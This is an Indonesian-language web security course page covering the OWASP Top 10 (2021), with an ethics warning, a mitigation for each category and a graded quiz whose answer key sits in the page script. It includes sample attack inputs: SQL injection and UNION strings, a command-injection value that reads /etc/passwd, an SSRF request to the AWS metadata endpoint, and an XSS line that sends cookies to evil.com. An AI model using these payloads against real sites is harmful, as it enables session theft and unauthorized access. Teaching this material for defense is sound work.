@@ -1,0 +1,256 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Modul 16: Web Security &amp; OWASP Top 10 — CyberSec Academy</title>
+  <meta name="description" content="Modul 16: OWASP Top 10 2021 lengkap — tiap kategori (Broken Access Control, Injection, SSRF, dll) dengan contoh serangan + mitigasi." />
+  <link rel="stylesheet" href="../css/style.css" />
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🐛</text></svg>" />
+</head>
+<body>
+
+<nav class="navbar">
+  <a href="../index.html" class="brand"><span class="logo">🛡️</span><span>CyberSec Academy</span></a>
+  <div class="nav-links">
+    <a href="../index.html">Beranda</a>
+    <a href="../index.html#modul">Modul</a>
+    <a href="../cheatsheets.html">Cheatsheets</a>
+    <a href="../praktik/index.html">Praktik</a>
+    <span class="progress-chip" id="progressChip">📊 0% selesai</span>
+  </div>
+</nav>
+
+<header class="module-hero">
+  <div class="mh-num">MODUL 16 · 🐛</div>
+  <h1>Web Security &amp; OWASP Top 10</h1>
+  <p class="mh-desc">Panduan lengkap OWASP Top 10 (2021): setiap kategori dijelaskan dengan contoh serangan nyata (kode/payload) dan mitigasinya — bukan sekadar daftar. Web security adalah bidang dengan lowongan &amp; bug bounty terbanyak.</p>
+</header>
+
+<div class="module-content">
+
+  <div class="info-box danger">
+    <div class="info-box-title">🚨 Etika</div>
+    <p>Semua teknik di bawah HANYA boleh diuji di lab milik sendiri (DVWA, WebGoat, PortSwigger Academy) atau program bug bounty resmi. Menguji situs orang lain tanpa izin = ilegal.</p>
+  </div>
+
+  <h2>1. Pengantar OWASP &amp; Top 10 2021</h2>
+  <p><strong>OWASP</strong> (Open Web Application Security Project) merilis daftar <strong>Top 10</strong> risiko keamanan web paling kritis, berdasarkan data nyata dari industri. Edisi 2021 menggeser fokus dari "sekadar injeksi" ke kategori yang lebih luas. Urutannya:</p>
+  <ol>
+    <li><strong>A01</strong> Broken Access Control</li>
+    <li><strong>A02</strong> Cryptographic Failures</li>
+    <li><strong>A03</strong> Injection</li>
+    <li><strong>A04</strong> Insecure Design</li>
+    <li><strong>A05</strong> Security Misconfiguration</li>
+    <li><strong>A06</strong> Vulnerable &amp; Outdated Components</li>
+    <li><strong>A07</strong> Identification &amp; Authentication Failures</li>
+    <li><strong>A08</strong> Software &amp; Data Integrity Failures</li>
+    <li><strong>A09</strong> Security Logging &amp; Monitoring Failures</li>
+    <li><strong>A10</strong> Server-Side Request Forgery (SSRF)</li>
+  </ol>
+
+  <h2>2. A01 — Broken Access Control</h2>
+  <p>Terjadi saat aplikasi gagal memeriksa apakah user <strong>berhak</strong> mengakses objek/aksi. <strong>IDOR</strong> (Insecure Direct Object Reference) adalah bentuk paling umum: memakai ID langsung tanpa otorisasi server.</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">contoh serangan — IDOR</span><button class="code-copy">📋 Copy</button></div><pre># URL normal user (lihat dokumen milik sendiri)
+https://app.com/document?id=100
+
+# Penyerang mengganti id ke milik orang lain:
+https://app.com/document?id=101   # → dokumen orang lain terbuka!</pre></div>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A01</div>
+    <p>Lakukan <strong>authorization check di sisi server pada SETIAP request</strong> (bukan cuma di UI), pakai referensi tidak langsung (UUID), dan tolak secara default (deny-by-default).</p>
+  </div>
+
+  <h2>3. A02 — Cryptographic Failures</h2>
+  <p>Dulu disebut "Sensitive Data Exposure". Risiko muncul saat data sensitif (password, kartu kredit) disimpan/dikirim <strong>tanpa enkripsi</strong> atau pakai kriptografi yang sudah usang (MD5/SHA-1 untuk password, TLS 1.0).</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">contoh — praktik salah</span><button class="code-copy">📋 Copy</button></div><pre># SALAH: password di-hash dengan MD5 (cepat & mudah di-crack)
+hash = md5(password)
+
+# SALAH: data kartu kredit disimpan plaintext
+db.save(card_number="4111111111111111")</pre></div>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A02</div>
+    <p>Enkripsi data saat transit (TLS 1.2+) &amp; saat istirahat (AES-256), hash password dengan algoritma lambat &amp; salted (<strong>bcrypt, scrypt, Argon2</strong>), jangan simpan data sensitif yang tak perlu.</p>
+  </div>
+
+  <h2>4. A03 — Injection</h2>
+  <p>Kategori terluas: SQL injection, XSS, command injection, LDAP/XXE. Akar masalahnya sama — <strong>input user diinterpretasikan sebagai kode</strong>.</p>
+
+  <h3>4a. SQL Injection</h3>
+  <div class="code-block"><div class="code-header"><span class="code-lang">sql — query rentan</span><button class="code-copy">📋 Copy</button></div><pre>SELECT * FROM users WHERE username = '$input' AND password = '$pass';</pre></div>
+  <p>Input <code class="inline">' OR '1'='1</code> sebagai password membuat query:</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">sql — hasil injeksi</span><button class="code-copy">📋 Copy</button></div><pre>SELECT * FROM users WHERE username = 'admin' AND password = '' OR '1'='1';
+-- '1'='1' selalu benar → login tanpa password!</pre></div>
+  <p>Varian lanjutan: <strong>UNION-based</strong> (<code class="inline">' UNION SELECT username, password FROM users --</code>), <strong>blind boolean</strong>, <strong>time-based</strong>.</p>
+
+  <h3>4b. XSS (Cross-Site Scripting)</h3>
+  <table class="net-table">
+    <tr><th>Jenis</th><th>Deskripsi</th></tr>
+    <tr><td>Reflected XSS</td><td>Script dipantulkan langsung dari request (lewat URL/param).</td></tr>
+    <tr><td>Stored XSS</td><td>Script tersimpan permanen di server (komentar, profil).</td></tr>
+    <tr><td>DOM-based XSS</td><td>Memanipulasi DOM di sisi client.</td></tr>
+  </table>
+  <div class="code-block"><div class="code-header"><span class="code-lang">payload xss</span><button class="code-copy">📋 Copy</button></div><pre>&lt;script&gt;alert(1)&lt;/script&gt;
+&lt;script&gt;document.location='https://evil.com/?c='+document.cookie&lt;/script&gt;</pre></div>
+
+  <h3>4c. Command Injection</h3>
+  <div class="code-block"><div class="code-header"><span class="code-lang">bash — input tak terfilter</span><button class="code-copy">📋 Copy</button></div><pre># Aplikasi menjalankan ping dengan input user:
+ping -c 4 $input
+
+# Penyerang memasukkan: 127.0.0.1; cat /etc/passwd
+# → perintah kedua ikut dieksekusi!</pre></div>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A03</div>
+    <p>Gunakan <strong>prepared statements / parameterized query</strong> (anti-SQLi), escape output + CSP + cookie HttpOnly (anti-XSS), dan hindari memanggil shell — pakai API/parameterized exec (anti-command injection).</p>
+  </div>
+
+  <h2>5. A04 — Insecure Design</h2>
+  <p>Berbeda dari bug implementasi — ini <strong>kesalahan desain</strong>: alur bisnis yang tidak aman sejak awal (misal tidak ada rate limit, alur reset password yang lemah, pertanyaan keamanan yang bisa ditebak).</p>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A04</div>
+    <p>Lakukan <strong>threat modeling</strong> (STRIDE) sejak fase desain, pakai <em>secure design patterns</em>, dan validasi alur bisnis dengan abuse-case testing.</p>
+  </div>
+
+  <h2>6. A05 — Security Misconfiguration</h2>
+  <p>Konfigurasi default yang dibiarkan: halaman error verbose, direktori terbuka, akun default, CORS permisif, cloud storage bucket yang public.</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">contoh — S3 bucket public</span><button class="code-copy">📋 Copy</button></div><pre># Bucket AWS S3 yang salah konfigurasi → bisa diakses publik:
+aws s3 ls s3://perusahaan-backup/   # tanpa kredensial!</pre></div>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A05</div>
+    <p>Terapkan <strong>hardening baseline</strong> (CIS Benchmarks), matikan fitur yang tak dipakai, jangan tampilkan stack trace ke user, dan rutin scan konfigurasi.</p>
+  </div>
+
+  <h2>7. A06 — Vulnerable &amp; Outdated Components</h2>
+  <p>Memakai library/framework dengan kerentanan yang sudah diketahui (misal Log4Shell 2021, library JS usang). <strong>Dependency scanning</strong> adalah kuncinya.</p>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A06</div>
+    <p>Inventarisasi dependensi (SBOM), pantau CVE lewat <code class="inline">npm audit</code> / OWASP Dependency-Check, dan update rutin dengan kebijakan patch yang jelas.</p>
+  </div>
+
+  <h2>8. A07 — Identification &amp; Authentication Failures</h2>
+  <p>Dulu "Broken Authentication". Contoh: password lemah tanpa kebijakan, tidak ada MFA, session ID mudah ditebak, credential stuffing tanpa rate limit.</p>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A07</div>
+    <p>Wajibkan <strong>MFA</strong>, kebijakan password yang sehat (panjang &gt; kompleksitas), session ID kuat &amp; aman, dan <strong>rate limiting + lockout</strong> pada login.</p>
+  </div>
+
+  <h2>9. A08 — Software &amp; Data Integrity Failures</h2>
+  <p>Kegagalan memverifikasi <strong>integritas</strong> update/deserialisasi (misal supply-chain attack lewat dependency berbahaya, insecure deserialization yang bisa RCE).</p>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A08</div>
+    <p>Tanda-tangani update (code signing), verifikasi hash dependency, dan hindari deserialisasi data dari sumber tak terpercaya.</p>
+  </div>
+
+  <h2>10. A09 — Security Logging &amp; Monitoring Failures</h2>
+  <p>Serangan tidak terdeteksi karena log kurang / tidak dimonitor. <strong>Dwell time</strong> (waktu penyerang di dalam tanpa terdeteksi) jadi panjang — rata-rata ratusan hari.</p>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A09</div>
+    <p>Log event penting (login, akses, perubahan data), integrasikan ke SIEM, set alert, dan pastikan log aman dari manipulasi.</p>
+  </div>
+
+  <h2>11. A10 — Server-Side Request Forgery (SSRF)</h2>
+  <p>Memaksa server melakukan request ke URL yang dipilih penyerang — sering untuk mengakses layanan internal (metadata cloud, internal API).</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">contoh serangan — SSRF ke metadata AWS</span><button class="code-copy">📋 Copy</button></div><pre># Aplikasi punya fitur "ambil URL" (fetch preview). Penyerang mengirim:
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+# 169.254.169.254 = endpoint metadata AWS
+# → kredensial IAM bocor!</pre></div>
+  <div class="info-box tip">
+    <div class="info-box-title">💡 Mitigasi A10</div>
+    <p>Validasi &amp; <strong>allowlist</strong> domain tujuan, blokir akses ke alamat internal/metadata (169.254.169.254), dan jalankan fetcher dengan least privilege.</p>
+  </div>
+
+  <h2>12. Burp Suite (Pengantar)</h2>
+  <p><strong>Burp Suite</strong> adalah tool utama pengujian web security. Komponen inti:</p>
+  <ul>
+    <li><strong>Proxy</strong> — mencegat &amp; memodifikasi request.</li>
+    <li><strong>Repeater</strong> — kirim ulang request yang dimodifikasi manual.</li>
+    <li><strong>Intruder</strong> — otomasi uji dengan banyak payload.</li>
+    <li><strong>Scanner</strong> — deteksi kerentanan otomatis (versi Pro).</li>
+  </ul>
+
+  <h2>13. Tutorial Praktik</h2>
+  <ol>
+    <li>Setup <strong>DVWA</strong> (Damn Vulnerable Web App) atau <strong>WebGoat</strong> di lingkungan lokal.</li>
+    <li>Latihan di <strong>PortSwigger Web Security Academy</strong> (gratis) — SQLi, XSS, SSRF step-by-step.</li>
+    <li>Pasang Burp Suite Community, konfigurasi proxy browser, coba Repeater.</li>
+  </ol>
+  <div class="code-block"><div class="code-header"><span class="code-lang">bash — cek SQLi dengan curl</span><button class="code-copy">📋 Copy</button></div><pre>curl "http://localhost/dvwa/vulnerabilities/sqli/?id=1'"
+gobuster dir -u http://localhost -w /usr/share/wordlists/dirb/common.txt</pre></div>
+
+  <h2>14. Referensi &amp; Sumber</h2>
+  <ul>
+    <li><strong>OWASP Top 10</strong> — <code class="inline">https://owasp.org/www-project-top-ten/</code></li>
+    <li><strong>PortSwigger Web Security Academy</strong> — <code class="inline">https://portswigger.net/web-security</code></li>
+    <li><strong>OWASP Cheat Sheet Series</strong> — <code class="inline">https://cheatsheetseries.owasp.org</code></li>
+    <li><strong>DVWA</strong> — <code class="inline">https://github.com/digininja/DVWA</code></li>
+  </ul>
+
+  <button class="complete-btn" id="completeBtn">✅ Tandai Modul Selesai</button>
+
+  <div class="quiz-container" data-slug="16-owasp" id="quiz16">
+    <h3>📝 Kuis Modul 16</h3>
+    <p class="quiz-intro">Jawab 5 soal berikut (minimal 3 benar / 60% untuk lulus).</p>
+
+    <div class="quiz-question">
+      <div class="q-text">1. Kategori #1 OWASP Top 10 2021 adalah…</div>
+      <label class="quiz-option"><input type="radio" name="q1" value="a"> Injection</label>
+      <label class="quiz-option"><input type="radio" name="q1" value="b"> Broken Access Control</label>
+      <label class="quiz-option"><input type="radio" name="q1" value="c"> SSRF</label>
+      <label class="quiz-option"><input type="radio" name="q1" value="d"> XSS</label>
+    </div>
+
+    <div class="quiz-question">
+      <div class="q-text">2. Mengakses objek orang lain dengan mengganti ID di URL (tanpa otorisasi server) adalah…</div>
+      <label class="quiz-option"><input type="radio" name="q2" value="a"> CSRF</label>
+      <label class="quiz-option"><input type="radio" name="q2" value="b"> XSS</label>
+      <label class="quiz-option"><input type="radio" name="q2" value="c"> IDOR</label>
+      <label class="quiz-option"><input type="radio" name="q2" value="d"> SSRF</label>
+    </div>
+
+    <div class="quiz-question">
+      <div class="q-text">3. Mitigasi utama SQL Injection adalah…</div>
+      <label class="quiz-option"><input type="radio" name="q3" value="a"> Menambah captcha</label>
+      <label class="quiz-option"><input type="radio" name="q3" value="b"> Prepared statements / parameterized query</label>
+      <label class="quiz-option"><input type="radio" name="q3" value="c"> Memakai HTTPS</label>
+      <label class="quiz-option"><input type="radio" name="q3" value="d"> Menghapus form login</label>
+    </div>
+
+    <div class="quiz-question">
+      <div class="q-text">4. Serangan yang memaksa server mengakses layanan internal (misal metadata cloud) adalah…</div>
+      <label class="quiz-option"><input type="radio" name="q4" value="a"> CSRF</label>
+      <label class="quiz-option"><input type="radio" name="q4" value="b"> XSS</label>
+      <label class="quiz-option"><input type="radio" name="q4" value="c"> SSRF</label>
+      <label class="quiz-option"><input type="radio" name="q4" value="d"> IDOR</label>
+    </div>
+
+    <div class="quiz-question">
+      <div class="q-text">5. Untuk menyimpan password, algoritma hashing yang paling tepat adalah…</div>
+      <label class="quiz-option"><input type="radio" name="q5" value="a"> MD5</label>
+      <label class="quiz-option"><input type="radio" name="q5" value="b"> SHA-1</label>
+      <label class="quiz-option"><input type="radio" name="q5" value="c"> bcrypt / Argon2 (lambat &amp; salted)</label>
+      <label class="quiz-option"><input type="radio" name="q5" value="d"> Base64</label>
+    </div>
+
+    <button class="quiz-btn">Periksa Jawaban</button>
+    <div class="quiz-result"></div>
+  </div>
+
+  <div class="module-nav">
+    <a href="15-kriptografi.html"><span class="nav-dir">← Sebelumnya</span><span class="nav-title">Kriptografi</span></a>
+    <a href="17-network-security.html" class="next"><span class="nav-dir">Berikutnya →</span><span class="nav-title">Network Security</span></a>
+  </div>
+
+</div>
+
+<footer class="footer">
+  <p>🛡️ CyberSec Academy — Modul 16. Lanjut ke Modul 17 untuk Network Security.</p>
+</footer>
+
+<script src="../js/app.js"></script>
+<script>
+  initQuiz('quiz16', ['b', 'c', 'b', 'c', 'c']);
+  initCompleteButton('16-owasp');
+</script>
+</body>
+</html>
